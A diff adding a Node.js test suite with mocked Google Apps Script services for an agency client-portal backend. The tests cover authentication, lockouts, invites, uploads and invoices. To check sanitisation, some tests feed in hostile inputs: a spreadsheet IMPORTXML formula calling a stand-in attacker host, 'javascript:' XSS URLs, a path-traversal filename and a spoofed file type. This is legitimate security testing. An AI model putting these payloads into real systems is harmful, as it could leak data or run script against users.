@@ -1,0 +1,1043 @@
+const fs = require('fs');
+const path = require('path');
+const vm = require('vm');
+const crypto = require('crypto');
+const assert = require('assert');
+
+const ROOT = path.resolve(__dirname, '..');
+const gsCode = fs.readFileSync(path.join(ROOT, 'backend', 'agency-hub-backend.gs'), 'utf8');
+
+function toSignedBytes(buf) {
+  return Array.from(buf, b => (b > 127 ? b - 256 : b));
+}
+
+function fromSignedBytes(arr) {
+  return Buffer.from(arr.map(b => (b < 0 ? b + 256 : b)));
+}
+
+function createSheet(name, rows) {
+  const data = (rows || []).map(r => r.slice());
+  return {
+    getName: () => name,
+    getLastRow: () => data.length,
+    getLastColumn: () => data.reduce((m, r) => Math.max(m, r.length), 0),
+    insertRowBefore: (pos) => {
+      data.splice(Math.max(0, pos - 1), 0, []);
+    },
+    getRange: (r, c, numR, numC) => {
+      const rr = numR || 1;
+      const cc = numC || 1;
+      const rng = {
+        getValues: () => Array.from({ length: rr }, (_, i) => Array.from({ length: cc }, (_, j) => (data[r - 1 + i] && data[r - 1 + i][c - 1 + j] !== undefined) ? data[r - 1 + i][c - 1 + j] : '')),
+        getDisplayValues: () => Array.from({ length: rr }, (_, i) => Array.from({ length: cc }, (_, j) => {
+          const val = (data[r - 1 + i] && data[r - 1 + i][c - 1 + j] !== undefined) ? data[r - 1 + i][c - 1 + j] : '';
+          if (val === true) return 'BENAR';
+          if (val === false) return 'SALAH';
+          if (typeof val === 'number') return val.toLocaleString('en-US');
+          return String(val);
+        })),
+        setValue: (v) => {
+          while (data.length < r) data.push([]);
+          while (data[r - 1].length < c) data[r - 1].push('');
+          data[r - 1][c - 1] = v;
+          return rng;
+        },
+        setValues: (vals) => {
+          vals.forEach((rowVals, i) => {
+            while (data.length < r + i) data.push([]);
+            rowVals.forEach((v, j) => {
+              while (data[r - 1 + i].length < c + j) data[r - 1 + i].push('');
+              data[r - 1 + i][c - 1 + j] = v;
+            });
+          });
+          return rng;
+        },
+        setFontWeight: () => rng
+      };
+      return rng;
+    },
+    getDataRange: () => ({
+      // Simulate Indonesian locale display formatting to prove backend reads via getValues()
+      getDisplayValues: () => data.map(r => r.map(v => {
+        if (v === undefined || v === null) return '';
+        if (v === true || v === 'TRUE') return 'BENAR';
+        if (v === false || v === 'FALSE') return 'SALAH';
+        if (typeof v === 'number') return v.toLocaleString('en-US');
+        return String(v);
+      })),
+      getValues: () => data.map(r => r.map(v => {
+        if (v === 'TRUE') return true;
+        if (v === 'FALSE') return false;
+        return v;
+      }))
+    }),
+    appendRow: (row) => data.push(row.slice()),
+    deleteRow: (r) => data.splice(r - 1, 1),
+    setFrozenRows: () => {},
+    _data: data
+  };
+}
+
+function makeFolder(id, name, registry) {
+  const f = {
+    id,
+    name,
+    children: [],
+    files: [],
+    getId: () => f.id,
+    getName: () => f.name,
+    getFoldersByName: (n) => {
+      const matches = f.children.filter(c => c.name === n);
+      let idx = 0;
+      return { hasNext: () => idx < matches.length, next: () => matches[idx++] };
+    },
+    createFolder: (n) => {
+      const child = makeFolder('fld_' + (registry.nextId++), n, registry);
+      f.children.push(child);
+      registry.folders[child.id] = child;
+      return child;
+    },
+    createFile: (blob) => {
+      const fid = 'fil_' + (registry.nextId++);
+      const fileObj = {
+        id: fid,
+        name: blob.name,
+        blob: blob,
+        parent: f,
+        sharing: null,
+        setSharing: (acc, perm) => { fileObj.sharing = { acc, perm }; },
+        getId: () => fid,
+        getUrl: () => 'https://drive.google.com/file/d/' + fid + '/view',
+        getBlob: () => fileObj.blob,
+        moveTo: (dest) => {
+          fileObj.parent.files = fileObj.parent.files.filter(x => x.id !== fid);
+          dest.files.push(fileObj);
+          fileObj.parent = dest;
+        }
+      };
+      f.files.push(fileObj);
+      registry.files[fid] = fileObj;
+      return fileObj;
+    }
+  };
+  return f;
+}
+
+const registry = { nextId: 1, folders: {}, files: {} };
+const rootDrive = makeFolder('1VGmPryh-6vOveD7knxisdwwh2QeiIiaY', 'Agency Hub Portal Root', registry);
+registry.folders[rootDrive.id] = rootDrive;
+
+const sheets = {};
+const ssObj = {
+  getSheetByName: (n) => sheets[n] || null,
+  insertSheet: (n) => { sheets[n] = createSheet(n, []); return sheets[n]; },
+  getUrl: () => 'https://docs.google.com/spreadsheets/d/mock-agency-hub/edit',
+  getId: () => 'mock-agency-hub'
+};
+
+const scriptProps = {};
+const scriptCache = {};
+const lockState = { held: false, acquisitions: 0, releases: 0 };
+const sentEmails = [];
+const sentTelegram = [];
+const logs = [];
+
+const ctx = {
+  console, JSON, Math, Date, Object, Array, String, Number, Boolean, RegExp, Error, parseInt, parseFloat, isNaN, encodeURIComponent, decodeURIComponent,
+  Logger: { log: (m) => logs.push(String(m)) },
+  SpreadsheetApp: {
+    getActiveSpreadsheet: () => ssObj,
+    getUi: () => ({ createMenu: () => ({ addItem: function () { return this; }, addToUi: function () {} }), alert: () => {} }),
+    flush: () => {}
+  },
+  Session: { getEffectiveUser: () => ({ getEmail: () => 'owner@agencyhub.id' }) },
+  PropertiesService: {
+    getScriptProperties: () => ({
+      getProperty: (k) => (Object.prototype.hasOwnProperty.call(scriptProps, k) ? scriptProps[k] : null),
+      setProperty: (k, v) => { scriptProps[k] = String(v); },
+      deleteProperty: (k) => { delete scriptProps[k]; },
+      getProperties: () => Object.assign({}, scriptProps)
+    })
+  },
+  CacheService: {
+    getScriptCache: () => ({
+      get: (k) => {
+        const entry = scriptCache[k];
+        if (!entry) return null;
+        if (entry.expiresAt && Date.now() >= entry.expiresAt) {
+          delete scriptCache[k];
+          return null;
+        }
+        return entry.val;
+      },
+      put: (k, v, ttlSec) => {
+        scriptCache[k] = { val: String(v), expiresAt: Date.now() + ((ttlSec || 600) * 1000) };
+      },
+      remove: (k) => { delete scriptCache[k]; }
+    })
+  },
+  LockService: {
+    getScriptLock: () => ({
+      waitLock: () => {
+        if (lockState.held) throw new Error('Re-entrant lock detected');
+        lockState.held = true;
+        lockState.acquisitions += 1;
+      },
+      releaseLock: () => {
+        lockState.held = false;
+        lockState.releases += 1;
+      }
+    })
+  },
+  MailApp: { sendEmail: (opts) => sentEmails.push(opts) },
+  DriveApp: {
+    getFolderById: (id) => {
+      if (!registry.folders[id]) throw new Error('Folder not found: ' + id);
+      return registry.folders[id];
+    },
+    getFileById: (id) => {
+      if (!registry.files[id]) throw new Error('File not found: ' + id);
+      return registry.files[id];
+    },
+    getFoldersByName: () => ({ hasNext: () => false }),
+    createFolder: (n) => makeFolder('fld_' + (registry.nextId++), n, registry),
+    Access: { ANYONE_WITH_LINK: 'ANYONE', PRIVATE: 'PRIVATE' },
+    Permission: { VIEW: 'VIEW', NONE: 'NONE' }
+  },
+  UrlFetchApp: {
+    fetch: (url, opts) => {
+      sentTelegram.push({ url, payload: JSON.parse(opts.payload) });
+      return { getResponseCode: () => 200, getContentText: () => JSON.stringify({ ok: true }) };
+    }
+  },
+  ContentService: {
+    createTextOutput: (t) => ({ _t: t, setMimeType: function () { return this; }, getContent: function () { return this._t; } }),
+    MimeType: { JSON: 'application/json' }
+  },
+  Utilities: {
+    DigestAlgorithm: { SHA_256: 'SHA_256' },
+    Charset: { UTF_8: 'UTF_8' },
+    computeDigest: (_alg, input) => {
+      const h = crypto.createHash('sha256').update(String(input), 'utf8').digest();
+      return toSignedBytes(h);
+    },
+    getUuid: () => crypto.randomUUID(),
+    formatDate: (d, _tz, fmt) => {
+      const dt = d instanceof Date ? d : new Date(d);
+      const y = String(dt.getFullYear());
+      const m = String(dt.getMonth() + 1).padStart(2, '0');
+      const day = String(dt.getDate()).padStart(2, '0');
+      if (fmt === 'yyyyMM') return y + m;
+      if (fmt === 'yyyyMMdd') return y + m + day;
+      if (fmt === 'yyyy-MM-dd') return y + '-' + m + '-' + day;
+      if (fmt === 'yyyy') return y;
+      return y + '-' + m + '-' + day + ' 13:05:00';
+    },
+    base64Decode: (s) => {
+      if (!/^[A-Za-z0-9+/=\s]+$/.test(String(s || ''))) throw new Error('Invalid base64');
+      return toSignedBytes(Buffer.from(String(s).replace(/\s+/g, ''), 'base64'));
+    },
+    base64Encode: (bytes) => fromSignedBytes(bytes).toString('base64'),
+    newBlob: (b, m, n) => ({
+      _bytes: b,
+      mimeType: m,
+      name: n,
+      getBytes: () => b,
+      getContentType: () => m
+    })
+  }
+};
+
+vm.createContext(ctx);
+vm.runInContext(gsCode, ctx);
+
+function callGet(params) {
+  return JSON.parse(ctx.doGet({ parameter: params }).getContent());
+}
+function callPost(body) {
+  const res = JSON.parse(ctx.doPost({ postData: { contents: JSON.stringify(body) } }).getContent());
+  assert.strictEqual(lockState.held, false, 'Lock must never remain held after doPost');
+  return res;
+}
+
+const PNG_B64 = Buffer.from([0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A, 0x00, 0x00]).toString('base64');
+const PDF_B64 = Buffer.from('%PDF-1.4\n%test\n').toString('base64');
+
+let passed = 0;
+function test(name, fn) {
+  fn();
+  passed += 1;
+}
+
+// 01-05: Setup, Blueprints, Drive, Ping, Routing
+test('01. Setup 9 sheets & remove default PIN', () => {
+  const res = ctx.setupAgencyHubDatabase();
+  assert.strictEqual(res.ok, true);
+  assert.strictEqual(Object.keys(sheets).length, 9);
+  assert.strictEqual(sheets.Settings._data.some(r => r[0] === 'ADMIN_PIN'), false);
+});
+
+test('02. Blueprints seeded & ROOT_DRIVE_FOLDER_ID present', () => {
+  assert.strictEqual(sheets.Blueprints._data.length, 4);
+  const sRow = sheets.Settings._data.find(r => r[0] === 'ROOT_DRIVE_FOLDER_ID');
+  assert.strictEqual(sRow[1], '1VGmPryh-6vOveD7knxisdwwh2QeiIiaY');
+});
+
+test('03. Drive root subfolders created', () => {
+  const names = rootDrive.children.map(c => c.name);
+  assert(names.includes('01_Incoming_Requests'));
+  assert(names.includes('02_Active_Projects'));
+});
+
+test('04. ping returns v2.0.0 on GET & POST', () => {
+  const p1 = callGet({ action: 'ping' });
+  const p2 = callPost({ action: 'ping' });
+  assert.strictEqual(p1.backend_version, '2.0.0');
+  assert.strictEqual(p2.backend_version, '2.0.0');
+});
+
+test('05. doGet rejects non-ping actions', () => {
+  const gBad = callGet({ action: 'getPortalState' });
+  assert.strictEqual(gBad.ok, false);
+});
+
+test('06. doPost rejects malformed, array, null, and unknown actions', () => {
+  const pBadJson = JSON.parse(ctx.doPost({ postData: { contents: '{bad' } }).getContent());
+  assert.strictEqual(pBadJson.error_code, 'VALIDATION');
+  const pNull = callPost(null);
+  assert.strictEqual(pNull.error_code, 'VALIDATION');
+  const pArr = callPost([1, 2]);
+  assert.strictEqual(pArr.error_code, 'VALIDATION');
+  const pUnknown = callPost({ action: 'nope' });
+  assert.strictEqual(pUnknown.error_code, 'VALIDATION');
+});
+
+// 07-12: Admin Auth, Setup, Lockout, Change Password, Logout
+let adminToken = '';
+test('07. getAuthStatus reports unconfigured & blocks early login', () => {
+  const st0 = callPost({ action: 'getAuthStatus' });
+  assert.strictEqual(st0.ok, true);
+  assert.strictEqual(st0.admin_configured, false);
+  const loginEarly = callPost({ action: 'adminLogin', password: 'somepassword' });
+  assert.strictEqual(loginEarly.ok, false);
+});
+
+test('08. adminSetupPassword rejects short password and accepts valid setup with agencyName', () => {
+  const shortPass = callPost({ action: 'adminSetupPassword', password: 'short' });
+  assert.strictEqual(shortPass.ok, false);
+  const setupOk = callPost({ action: 'adminSetupPassword', password: 'StudioKuat!2026', agencyName: 'Karsa Studio' });
+  assert.strictEqual(setupOk.ok, true);
+  assert.strictEqual(setupOk.agency_name, 'Karsa Studio');
+  adminToken = setupOk.adminToken;
+  const st1 = callPost({ action: 'getAuthStatus' });
+  assert.strictEqual(st1.admin_configured, true);
+  assert.strictEqual(st1.agency_name, 'Karsa Studio');
+});
+
+test('09. adminSetupPassword blocks duplicate setup with CONFLICT', () => {
+  const conflict = callPost({ action: 'adminSetupPassword', password: 'AnotherStrongPassword1!' });
+  assert.strictEqual(conflict.ok, false);
+  assert.strictEqual(conflict.error_code, 'CONFLICT');
+});
+
+test('10. adminLogin triggers 15-min lockout after 5 failures & onOpen resets lockout', () => {
+  for (let i = 0; i < 4; i++) {
+    const fail = callPost({ action: 'adminLogin', password: 'WrongPassword!' });
+    assert.strictEqual(fail.ok, false);
+    assert.strictEqual(fail.locked, undefined);
+  }
+  const fifth = callPost({ action: 'adminLogin', password: 'WrongPassword!' });
+  assert.strictEqual(fifth.ok, false);
+  assert.strictEqual(fifth.locked, true);
+  assert(fifth.retry_after_sec > 0);
+  const blocked = callPost({ action: 'adminLogin', password: 'StudioKuat!2026' });
+  assert.strictEqual(blocked.locked, true);
+
+  ctx.resetAdminLoginLockout();
+  const ok = callPost({ action: 'adminLogin', password: 'StudioKuat!2026' });
+  assert.strictEqual(ok.ok, true);
+  adminToken = ok.adminToken;
+});
+
+test('11. adminChangePassword validates currentPassword & rotates token', () => {
+  const badCur = callPost({ action: 'adminChangePassword', adminToken, currentPassword: 'wrong', newPassword: 'NewStrongPass!2026' });
+  assert.strictEqual(badCur.ok, false);
+  const chg = callPost({ action: 'adminChangePassword', adminToken, currentPassword: 'StudioKuat!2026', newPassword: 'NewStrongPass!2026' });
+  assert.strictEqual(chg.ok, true);
+  assert.notStrictEqual(chg.adminToken, adminToken);
+  const oldRejected = callPost({ action: 'adminGetOverview', adminToken });
+  assert.strictEqual(oldRejected.authExpired, true);
+  adminToken = chg.adminToken;
+});
+
+test('12. adminLogout invalidates admin session', () => {
+  const logoutRes = callPost({ action: 'adminLogout', adminToken });
+  assert.strictEqual(logoutRes.ok, true);
+  const afterLogout = callPost({ action: 'adminGetOverview', adminToken });
+  assert.strictEqual(afterLogout.authExpired, true);
+  const reLogin = callPost({ action: 'adminLogin', password: 'NewStrongPass!2026' });
+  assert.strictEqual(reLogin.ok, true);
+  adminToken = reLogin.adminToken;
+});
+
+// 13-20: Stage 0 Invites, Attachments, Lead Submit, Passcode, Throttle
+let inviteObj;
+test('13. adminCreateInvite generates invite_code + 32-hex invite_token', () => {
+  inviteObj = callPost({
+    action: 'adminCreateInvite',
+    adminToken,
+    invite: { prospect_name: 'PT Berkah Mandiri', prospect_email: 'berkah@example.id', prospect_wa: '6281200011122', preset_blueprint_id: 'COMPANY_PROFILE', custom_note: 'Undangan VIP' }
+  });
+  assert.strictEqual(inviteObj.ok, true);
+  assert(inviteObj.invite_code.startsWith('INVREQ-'));
+  assert.strictEqual(inviteObj.invite_token.length, 32);
+});
+
+test('14. getRequestConfig rejects sequential invite code & accepts inviteToken', () => {
+  const seqAttempt = callPost({ action: 'getRequestConfig', inviteToken: inviteObj.invite_code });
+  assert.strictEqual(seqAttempt.ok, false);
+  assert.strictEqual(seqAttempt.inviteInvalid, true);
+  const tokAttempt = callPost({ action: 'getRequestConfig', inviteToken: inviteObj.invite_token });
+  assert.strictEqual(tokAttempt.ok, true);
+  assert.strictEqual(tokAttempt.invite.prospect_name, 'PT Berkah Mandiri');
+  assert.strictEqual(tokAttempt.blueprints.length, 3);
+});
+
+test('15. uploadRequestAttachment rejects spoofed magic bytes & invalid base64', () => {
+  const fakePng = callPost({
+    action: 'uploadRequestAttachment',
+    inviteToken: inviteObj.invite_token,
+    fileName: 'evil.png',
+    mimeType: 'image/png',
+    base64Data: PDF_B64
+  });
+  assert.strictEqual(fakePng.ok, false);
+  const badB64 = callPost({
+    action: 'uploadRequestAttachment',
+    inviteToken: inviteObj.invite_token,
+    fileName: 'bad.pdf',
+    mimeType: 'application/pdf',
+    base64Data: '!!!notbase64!!!'
+  });
+  assert.strictEqual(badB64.ok, false);
+});
+
+let uploadedAtt;
+test('16. uploadRequestAttachment sanitizes filename & saves file PRIVATE', () => {
+  uploadedAtt = callPost({
+    action: 'uploadRequestAttachment',
+    inviteToken: inviteObj.invite_token,
+    fileName: '../brief-awal.pdf',
+    mimeType: 'application/pdf',
+    base64Data: PDF_B64
+  });
+  assert.strictEqual(uploadedAtt.ok, true);
+  assert.strictEqual(uploadedAtt.file_name, 'brief-awal.pdf');
+  const fObj = registry.files[uploadedAtt.drive_file_id];
+  assert.strictEqual(fObj.sharing.acc, 'PRIVATE');
+});
+
+let leadSubmit;
+test('17. submitProjectRequest saves Lead, escapes formula, strips XSS URLs & emails', () => {
+  leadSubmit = callPost({
+    action: 'submitProjectRequest',
+    inviteToken: inviteObj.invite_token,
+    clientName: '=IMPORTXML("https://evil.test","//a")',
+    companyName: 'PT Berkah Mandiri',
+    clientEmail: 'berkah@example.id',
+    clientWa: '6281200011122',
+    blueprintId: 'COMPANY_PROFILE',
+    projectType: 'Website Company Profile',
+    budgetRange: 'Rp 5 Juta - Rp 10 Juta',
+    targetDeadline: '2 Minggu',
+    briefSummary: 'Company profile modern.',
+    attachments: [
+      uploadedAtt,
+      { file_name: 'xss.pdf', file_url: 'javascript:alert(1)', view_url: 'javascript:alert(1)' }
+    ]
+  });
+  assert.strictEqual(leadSubmit.ok, true);
+  assert(leadSubmit.request_id.startsWith('REQ-'));
+  const leadRow = sheets.Leads._data[sheets.Leads._data.length - 1];
+  assert(leadRow[2].startsWith("'="), 'Formula prefix must be escaped');
+  const storedAtts = JSON.parse(leadRow[12]);
+  assert.strictEqual(storedAtts.length, 1, 'javascript: attachment must be stripped');
+  assert(sentEmails.some(e => e.to === 'owner@agencyhub.id'));
+  assert(sentEmails.some(e => e.to === 'berkah@example.id'));
+});
+
+test('18. USED invite replay rejected across getRequestConfig, upload & submit', () => {
+  const cfg = callPost({ action: 'getRequestConfig', inviteToken: inviteObj.invite_token });
+  assert.strictEqual(cfg.ok, false);
+  assert.strictEqual(cfg.inviteUsed, true);
+  const up = callPost({
+    action: 'uploadRequestAttachment',
+    inviteToken: inviteObj.invite_token,
+    fileName: 'a.pdf',
+    mimeType: 'application/pdf',
+    base64Data: PDF_B64
+  });
+  assert.strictEqual(up.ok, false);
+  const sub = callPost({
+    action: 'submitProjectRequest',
+    inviteToken: inviteObj.invite_token,
+    clientName: 'Replay',
+    clientWa: '628111'
+  });
+  assert.strictEqual(sub.ok, false);
+  assert.strictEqual(sub.inviteUsed, true);
+});
+
+test('19. Stage 0 passcode gate hides blueprints & locks after 5 wrong tries', () => {
+  const saveSet = callPost({ action: 'adminSaveSettings', adminToken, settings: { PUBLIC_REQUEST_PASSCODE: 'HUB2026' } });
+  assert.strictEqual(saveSet.ok, true);
+
+  const cfgLocked = callPost({ action: 'getRequestConfig' });
+  assert.strictEqual(cfgLocked.requires_passcode, true);
+  assert.strictEqual(cfgLocked.passcode_verified, false);
+  assert.strictEqual(cfgLocked.blueprints.length, 0);
+
+  const rejSub = callPost({ action: 'submitProjectRequest', clientName: 'X', clientWa: '628111' });
+  assert.strictEqual(rejSub.authExpired, true);
+
+  for (let i = 0; i < 4; i++) {
+    assert.strictEqual(callPost({ action: 'verifyRequestPasscode', passcode: 'BAD' }).ok, false);
+  }
+  assert.strictEqual(callPost({ action: 'verifyRequestPasscode', passcode: 'BAD' }).locked, true);
+});
+
+test('20. verifyRequestPasscode unlocks config & PUBLIC_REQUEST_ENABLED=false blocks public', () => {
+  delete scriptCache.lock_passcode;
+  const okPass = callPost({ action: 'verifyRequestPasscode', passcode: 'HUB2026' });
+  assert.strictEqual(okPass.ok, true);
+  assert(okPass.intakeToken);
+
+  const cfgOpen = callPost({ action: 'getRequestConfig', intakeToken: okPass.intakeToken });
+  assert.strictEqual(cfgOpen.passcode_verified, true);
+  assert.strictEqual(cfgOpen.blueprints.length, 3);
+
+  callPost({ action: 'adminSaveSettings', adminToken, settings: { PUBLIC_REQUEST_ENABLED: false } });
+  const pubOff = callPost({ action: 'submitProjectRequest', intakeToken: okPass.intakeToken, clientName: 'X', clientWa: '628111' });
+  assert.strictEqual(pubOff.ok, false);
+  callPost({ action: 'adminSaveSettings', adminToken, settings: { PUBLIC_REQUEST_ENABLED: true, CLEAR_PUBLIC_PASSCODE: true } });
+});
+
+test('21. Stage 0 per-email throttle limits 3 requests/hour', () => {
+  for (let i = 0; i < 3; i++) {
+    const r = callPost({ action: 'submitProjectRequest', clientName: 'Lead ' + i, clientEmail: 'spam@example.id', clientWa: '6281222' });
+    assert.strictEqual(r.ok, true);
+  }
+  const fourth = callPost({ action: 'submitProjectRequest', clientName: 'Lead 4', clientEmail: 'spam@example.id', clientWa: '6281222' });
+  assert.strictEqual(fourth.ok, false);
+  assert.strictEqual(fourth.error_code, 'RATE_LIMITED');
+});
+
+// 22-27: Lead Management, Conversion, Overview Secret Masking
+test('22. adminUpdateLeadStatus validates whitelist & blocks manual CONVERTED', () => {
+  const bad = callPost({ action: 'adminUpdateLeadStatus', adminToken, requestId: leadSubmit.request_id, status: 'INVALID' });
+  assert.strictEqual(bad.ok, false);
+  const convBlock = callPost({ action: 'adminUpdateLeadStatus', adminToken, requestId: leadSubmit.request_id, status: 'CONVERTED' });
+  assert.strictEqual(convBlock.ok, false);
+  const ok = callPost({ action: 'adminUpdateLeadStatus', adminToken, requestId: leadSubmit.request_id, status: 'FOLLOW_UP' });
+  assert.strictEqual(ok.status, 'FOLLOW_UP');
+});
+
+let convRes;
+let clientPin;
+test('23. adminConvertLeadToProject creates project, access_token, generated PIN & Drive tree', () => {
+  convRes = callPost({
+    action: 'adminConvertLeadToProject',
+    adminToken,
+    requestId: leadSubmit.request_id,
+    options: { blueprint_id: 'COMPANY_PROFILE', package_price: 'Rp 6.000.000' }
+  });
+  assert.strictEqual(convRes.ok, true);
+  assert(convRes.project_id.startsWith('PRJ-'));
+  assert.strictEqual(convRes.access_token.length, 32);
+  assert.strictEqual(convRes.generated_client_pin.length, 6);
+  clientPin = convRes.generated_client_pin;
+  const projTreeRoot = registry.folders[convRes.drive_folder_id];
+  const briefSub = projTreeRoot.children.find(c => c.name === '01_Brief_&_Proposal');
+  assert(briefSub.files.some(f => f.id === uploadedAtt.drive_file_id));
+});
+
+test('24. Repeat conversion is idempotent & converted lead cannot revert status', () => {
+  const repeat = callPost({ action: 'adminConvertLeadToProject', adminToken, requestId: leadSubmit.request_id });
+  assert.strictEqual(repeat.already_converted, true);
+  assert.strictEqual(repeat.project_id, convRes.project_id);
+  const revLead = callPost({ action: 'adminUpdateLeadStatus', adminToken, requestId: leadSubmit.request_id, status: 'NEW' });
+  assert.strictEqual(revLead.ok, false);
+});
+
+test('25. adminConvertLeadToProject rejects duplicate custom project_id with CONFLICT', () => {
+  const extraLead = callPost({ action: 'submitProjectRequest', clientName: 'Other', clientWa: '6281999' });
+  const dupConv = callPost({
+    action: 'adminConvertLeadToProject',
+    adminToken,
+    requestId: extraLead.request_id,
+    options: { project_id: convRes.project_id }
+  });
+  assert.strictEqual(dupConv.ok, false);
+  assert.strictEqual(dupConv.error_code, 'CONFLICT');
+});
+
+test('26. adminGetOverview masks secrets & project PIN hashes', () => {
+  callPost({
+    action: 'adminSaveSettings',
+    adminToken,
+    settings: { TELEGRAM_BOT_TOKEN: '123456:SECRET_TOKEN', TELEGRAM_CHAT_ID: '998877', TELEGRAM_ENABLED: true }
+  });
+  const ov = callPost({ action: 'adminGetOverview', adminToken });
+  assert.strictEqual(ov.ok, true);
+  assert.strictEqual(ov.settings.has_telegram_token, true);
+  assert.strictEqual(ov.settings.TELEGRAM_BOT_TOKEN, undefined);
+  assert.strictEqual(ov.settings.PUBLIC_REQUEST_PASSCODE, undefined);
+  assert.strictEqual(ov.settings.ADMIN_PIN, undefined);
+
+  const p = ov.projects.find(x => x.project_id === convRes.project_id);
+  assert.strictEqual(p.has_access_pin, true);
+  assert.strictEqual(p.access_pin, undefined);
+  assert.strictEqual(p.access_pin_hash, undefined);
+  assert.strictEqual(p.access_pin_salt, undefined);
+  assert.strictEqual(p.access_token, convRes.access_token);
+});
+
+test('27. adminSaveSettings preserves blank Telegram token & validates AGENCY_NAME', () => {
+  callPost({ action: 'adminSaveSettings', adminToken, settings: { TELEGRAM_BOT_TOKEN: '' } });
+  assert.strictEqual(scriptProps.TELEGRAM_BOT_TOKEN, '123456:SECRET_TOKEN');
+  const nameRes = callPost({ action: 'adminSaveSettings', adminToken, settings: { AGENCY_NAME: 'Karsa\nStudio\r\n' + 'X'.repeat(70) } });
+  assert.strictEqual(nameRes.ok, true);
+  assert(nameRes.agency_name.length <= 60);
+  assert(!nameRes.agency_name.includes('\n'));
+  callPost({ action: 'adminSaveSettings', adminToken, settings: { AGENCY_NAME: 'Karsa Studio' } });
+});
+
+// 28-33: Client Portal Meta, PIN Lockout, Reset PIN, Save Project, Preview, Milestones
+let clientToken = '';
+test('28. getPortalMeta rejects sequential PRJ-... & accepts accessToken', () => {
+  const seqMeta = callPost({ action: 'getPortalMeta', accessToken: convRes.project_id });
+  assert.strictEqual(seqMeta.notFound, true);
+  const meta = callPost({ action: 'getPortalMeta', accessToken: convRes.access_token });
+  assert.strictEqual(meta.ok, true);
+  assert.strictEqual(meta.requiresClientPin, true);
+  assert.strictEqual(meta.project_id, convRes.project_id);
+  assert.strictEqual(meta.agency_name, 'Karsa Studio');
+});
+
+test('29. verifyClientPin enforces 5-attempt lockout & adminResetClientPin clears it', () => {
+  for (let i = 0; i < 4; i++) {
+    assert.strictEqual(callPost({ action: 'verifyClientPin', accessToken: convRes.access_token, clientPin: '000000' }).pinInvalid, true);
+  }
+  const locked = callPost({ action: 'verifyClientPin', accessToken: convRes.access_token, clientPin: '000000' });
+  assert.strictEqual(locked.locked, true);
+
+  const resetRes = callPost({ action: 'adminResetClientPin', adminToken, projectId: convRes.project_id });
+  assert.strictEqual(resetRes.ok, true);
+  clientPin = resetRes.generated_client_pin;
+
+  const okVerify = callPost({ action: 'verifyClientPin', accessToken: convRes.access_token, clientPin });
+  assert.strictEqual(okVerify.ok, true);
+  clientToken = okVerify.clientToken;
+});
+
+test('30. getPortalState rejects expired/invalid clientToken with authExpired', () => {
+  const badTok = callPost({ action: 'getPortalState', clientToken: 'nonexistent-token' });
+  assert.strictEqual(badTok.ok, false);
+  assert.strictEqual(badTok.authExpired, true);
+});
+
+test('31. adminSaveProject rejects empty project_id & preserves is_portal_active=false', () => {
+  const emptyErr = callPost({ action: 'adminSaveProject', adminToken, project: { project_id: '' } });
+  assert.strictEqual(emptyErr.ok, false);
+
+  callPost({ action: 'adminSaveProject', adminToken, project: { project_id: convRes.project_id, is_portal_active: false } });
+  assert.strictEqual(callPost({ action: 'getPortalMeta', accessToken: convRes.access_token }).portalDisabled, true);
+
+  callPost({
+    action: 'adminSaveProject',
+    adminToken,
+    project: {
+      project_id: convRes.project_id,
+      active_pages: { kickoff: true, proposal: true, revisi: true, data: true, invoice: true, uat: true, golive: false, bast: false }
+    }
+  });
+  assert.strictEqual(callPost({ action: 'getPortalMeta', accessToken: convRes.access_token }).portalDisabled, true);
+  callPost({ action: 'adminSaveProject', adminToken, project: { project_id: convRes.project_id, is_portal_active: true } });
+});
+
+test('32. adminPreviewPortal returns preview:true state', () => {
+  const prev = callPost({ action: 'adminPreviewPortal', adminToken, projectId: convRes.project_id });
+  assert.strictEqual(prev.ok, true);
+  assert.strictEqual(prev.preview, true);
+});
+
+test('33. adminSaveMilestones sanitizes javascript: URLs', () => {
+  const msRes = callPost({
+    action: 'adminSaveMilestones',
+    adminToken,
+    projectId: convRes.project_id,
+    milestones: {
+      urls: { staging: 'https://staging.example.id', live: 'javascript:alert(1)', design: '', admin: '' },
+      phases: []
+    }
+  });
+  assert.strictEqual(msRes.ok, true);
+  const portal = callPost({ action: 'getPortalState', clientToken });
+  assert.strictEqual(portal.milestones.urls.staging, 'https://staging.example.id');
+  assert.strictEqual(portal.milestones.urls.live, '');
+});
+
+// 34-35: Blueprint Protection
+test('34. adminSaveBlueprint rejects empty ID & adminDeleteBlueprint protects defaults', () => {
+  assert.strictEqual(callPost({ action: 'adminSaveBlueprint', adminToken, blueprint: { blueprint_id: '' } }).ok, false);
+  assert.strictEqual(callPost({ action: 'adminDeleteBlueprint', adminToken, blueprintId: 'COMPANY_PROFILE' }).ok, false);
+  assert.strictEqual(callPost({ action: 'adminDeleteBlueprint', adminToken, blueprintId: 'LANDING_PAGE' }).ok, false);
+  assert.strictEqual(callPost({ action: 'adminDeleteBlueprint', adminToken, blueprintId: 'CUSTOM_BLANK' }).ok, false);
+});
+
+test('35. adminDeleteBlueprint rejects custom blueprint in use (with count) & deletes unused', () => {
+  const bpSave = callPost({
+    action: 'adminSaveBlueprint',
+    adminToken,
+    blueprint: { blueprint_id: 'SAAS_MVP', name: 'SaaS MVP', category: 'Web App', default_price: 'Rp 15.000.000' }
+  });
+  assert.strictEqual(bpSave.ok, true);
+  const newProj = callPost({
+    action: 'adminSaveProject',
+    adminToken,
+    project: { project_id: 'PRJ-SAAS-TEST', blueprint_id: 'SAAS_MVP', client_name: 'PT SaaS' }
+  });
+  assert.strictEqual(newProj.ok, true);
+
+  const delInUse = callPost({ action: 'adminDeleteBlueprint', adminToken, blueprintId: 'SAAS_MVP' });
+  assert.strictEqual(delInUse.ok, false);
+  assert(delInUse.error.includes('1 proyek'));
+
+  callPost({ action: 'adminSaveBlueprint', adminToken, blueprint: { blueprint_id: 'TEMP_BP', name: 'Temp' } });
+  const delOk = callPost({ action: 'adminDeleteBlueprint', adminToken, blueprintId: 'TEMP_BP' });
+  assert.strictEqual(delOk.ok, true);
+});
+
+// 36-39: Invoices, Assets, Payment Proof Privacy & Transitions
+let invUnpaid;
+let invDraft;
+test('36. adminSaveInvoice validates items, status whitelist & discount clamp', () => {
+  assert.strictEqual(callPost({ action: 'adminSaveInvoice', adminToken, invoice: { project_id: convRes.project_id, title: 'Empty', items: [] } }).ok, false);
+  assert.strictEqual(callPost({ action: 'adminSaveInvoice', adminToken, invoice: { project_id: convRes.project_id, title: 'Bad', status: 'BOGUS', items: [{ description: 'X', qty: 1, unit_price: 1000 }] } }).ok, false);
+
